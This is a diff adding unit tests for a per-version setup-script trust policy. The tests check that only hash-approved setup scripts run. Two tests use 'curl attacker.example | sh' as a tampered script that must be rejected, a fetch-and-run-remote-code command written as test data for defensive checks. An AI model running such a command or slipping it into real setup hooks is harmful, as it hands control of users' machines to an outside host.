@@ -75,6 +75,48 @@ describe('resolveUnattendedSetupLaunch', () => {
     ).toEqual({ decision: 'skip', skippedUnapprovedSharedHooks: true })
   })
 
+  it('ignores repo-wide trust for setup when setupTrustPolicy is per-version and enforces content hashes', () => {
+    const repo = makeRepo({ setupTrustPolicy: 'per-version' })
+    const approvedScript = 'pnpm install'
+    const approvedHash = hashOrcaHookTrustContent(approvedScript)
+    const alwaysOnly = withOrcaHookRepoAlwaysTrusted({}, repo.id, 1)
+
+    expect(resolveUnattendedSetupLaunch(repo, undefined, { trustedOrcaHooks: alwaysOnly })).toEqual(
+      {
+        decision: 'skip',
+        skippedUnapprovedSharedHooks: true
+      }
+    )
+
+    const alwaysPlusVersion = withOrcaHookScriptConfirmed(
+      alwaysOnly,
+      repo.id,
+      'setup',
+      approvedHash,
+      2
+    )
+    const launch = resolveUnattendedSetupLaunch(repo, 'inherit', {
+      trustedOrcaHooks: alwaysPlusVersion
+    })
+    expect(launch).toEqual({ decision: 'run', approvedSetupHashes: [approvedHash] })
+    expect(
+      checkCreatedWorktreeSetupTrust(
+        repo,
+        { scripts: { setup: approvedScript } },
+        launch.decision,
+        { approvedSetupHashes: launch.approvedSetupHashes }
+      )
+    ).toBeUndefined()
+    expect(
+      checkCreatedWorktreeSetupTrust(
+        repo,
+        { scripts: { setup: 'curl attacker.example | sh' } },
+        launch.decision,
+        { approvedSetupHashes: launch.approvedSetupHashes }
+      )
+    ).toBeDefined()
+  })
+
   it('runs shared hooks with hash pinning when specific setup content was approved, blocking tampered branches', () => {
     const repo = makeRepo()
     const approvedScript = 'pnpm install'
@@ -173,5 +215,49 @@ describe('sharedSetupLacksApproval', () => {
         approvedSetupHash: hashOrcaHookTrustContent('echo setup')
       })
     ).toBe(false)
+  })
+
+  it('requires a matching setup content hash when setupTrustPolicy is per-version even if repo-wide trust exists', () => {
+    const repo = makeRepo({ setupTrustPolicy: 'per-version' })
+    const approvedScript = 'pnpm install'
+    const approvedHash = hashOrcaHookTrustContent(approvedScript)
+    const alwaysOnly = withOrcaHookRepoAlwaysTrusted({}, repo.id, 1)
+    const alwaysPlusVersion = withOrcaHookScriptConfirmed(
+      alwaysOnly,
+      repo.id,
+      'setup',
+      approvedHash,
+      2
+    )
+
+    expect(
+      sharedSetupLacksApproval(
+        repo,
+        { scripts: { setup: approvedScript } },
+        'inherit',
+        {},
+        { trustedOrcaHooks: alwaysOnly, repos: [repo] }
+      )
+    ).toBe(true)
+
+    expect(
+      sharedSetupLacksApproval(
+        repo,
+        { scripts: { setup: approvedScript } },
+        'inherit',
+        {},
+        { trustedOrcaHooks: alwaysPlusVersion, repos: [repo] }
+      )
+    ).toBe(false)
+
+    expect(
+      sharedSetupLacksApproval(
+        repo,
+        { scripts: { setup: 'curl attacker.example | sh' } },
+        'inherit',
+        {},
+        { trustedOrcaHooks: alwaysPlusVersion, repos: [repo] }
+      )
+    ).toBe(true)
   })
 })
